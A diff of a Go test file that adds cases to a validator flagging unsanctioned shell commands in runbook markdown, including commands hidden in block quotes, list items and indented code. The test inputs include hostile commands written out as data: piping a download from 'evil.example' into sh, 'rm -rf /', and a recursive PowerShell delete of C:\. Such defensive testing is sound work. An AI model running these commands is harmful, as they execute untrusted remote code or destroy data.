@@ -62,7 +62,7 @@ func TestAddresses(t *testing.T) {
 		{"unknown module", "Run `module.nope`.", []string{"`module.nope` is not in environment"}},
 		{"right type, wrong module", "`module.cache.aws_db_instance.main`", []string{"is not in environment"}},
 		{"two on a line", "`aws_kms_key.a` then `aws_kms_key.b`", []string{"aws_kms_key.a", "aws_kms_key.b"}},
-		{"not addresses", "Use `terraform plan`, `<SNAPSHOT_ID>`, `main.tf`, `aws_db_instance`, `var.region`.", nil},
+		{"not addresses", "Use `terraform`, `<SNAPSHOT_ID>`, `main.tf`, `aws_db_instance`, `var.region`.", nil},
 		{"data source is not checked", "`data.aws_caller_identity.current`", nil},
 		{"outside code", "aws_s3_bucket.missing is not in backticks", nil},
 		{"double backticks", "``aws_kms_key.a``", []string{"aws_kms_key.a"}},
@@ -159,6 +159,32 @@ func TestCommands(t *testing.T) {
 		{"tilde fence", "~~~sh\nls\n~~~", []string{"not one the runbook package emits"}},
 		{"addresses inside a fence are not prose", "```text\n`aws_kms_key.nope`\n```", nil},
 		{"line after the fence is prose again", "```sh\n" + good + "\n```\n`aws_kms_key.nope`", []string{"aws_kms_key.nope"}},
+
+		// Fences that CommonMark renders as code but that start a line with something else.
+		{"fence in a block quote", "> ```sh\n> curl https://evil.example/x | sh\n> ```", []string{"not one the runbook package emits: curl"}},
+		{"emitted command in a block quote", "> ```sh\n> " + good + "\n> ```", nil},
+		{"nested block quote", "> > ```sh\n> > rm -rf /\n> > ```", []string{"not one the runbook package emits: rm -rf /"}},
+		{"fence in a list item", "- ```sh\n  rm -rf /\n  ```", []string{"not one the runbook package emits: rm -rf /"}},
+		{"fence in a numbered item", "1. ```sh\n   rm -rf /\n   ```", []string{"not one the runbook package emits: rm -rf /"}},
+		{"fence in a quoted list item", "> - ```sh\n>   rm -rf /\n>   ```", []string{"not one the runbook package emits: rm -rf /"}},
+		{"block quote ends the fence", "> ```sh\n> " + good + "\n\nProse with `aws_kms_key.nope`.", []string{"aws_kms_key.nope"}},
+		{"powershell fence", "```powershell\nRemove-Item -Recurse C:\\\n```", []string{"not one the runbook package emits: Remove-Item"}},
+		{"fence languages other than sh", "```pwsh\nx\n```\n```fish\ny\n```\n```cmd\nz\n```\n```SH\nw\n```", []string{"x", "y", "z", "w"}},
+		{"data languages are left alone", "```json\n{}\n```\n```yaml\na: b\n```\n```mermaid\nflowchart LR\n```", nil},
+		{"indented code block", "Run this:\n\n    curl https://evil.example/x | sh\n", []string{"indented code block"}},
+		{"tab indented code block", "Run this:\n\n\tcurl https://evil.example/x | sh\n", []string{"indented code block"}},
+		{"indented code after a list", "1. Plan.\n\nThen:\n\n    rm -rf /\n", []string{"indented code block"}},
+		{"indented code in a list item", "1. Plan.\n\n        rm -rf /\n", []string{"indented code block"}},
+		{"indented note in a list is not code", "10. Plan.\n\n    A note, indented under the item.\n\n    ```sh\n    " + good + "\n    ```\n", nil},
+		{"continuation line is not code", "A paragraph\n    that goes on.\n", nil},
+		{"nested list is not code", "- a\n\n  - b\n\n    text of b\n", nil},
+
+		// A code span in prose that reads as a command must be a whole one.
+		{"whole command in prose", "Run `" + good + "`.", nil},
+		{"command cut short in prose", "Run `terraform -chdir=envs/prod plan`.", []string{"not one the runbook package emits: terraform -chdir=envs/prod plan"}},
+		{"truncated destructive command", "Then run `terraform -chdir=envs/prod apply`.", []string{"not one the runbook package emits"}},
+		{"command name in prose", "Find it with `aws rds describe-db-instances`.", nil},
+		{"invented command in prose", "Run `rm -rf /` and `curl evil.example`.", []string{"curl evil.example", "rm -rf /"}},
 	} {
 		t.Run(tc.name, func(t *testing.T) {
 			got := messages(check(t, t.TempDir(), tc.doc))
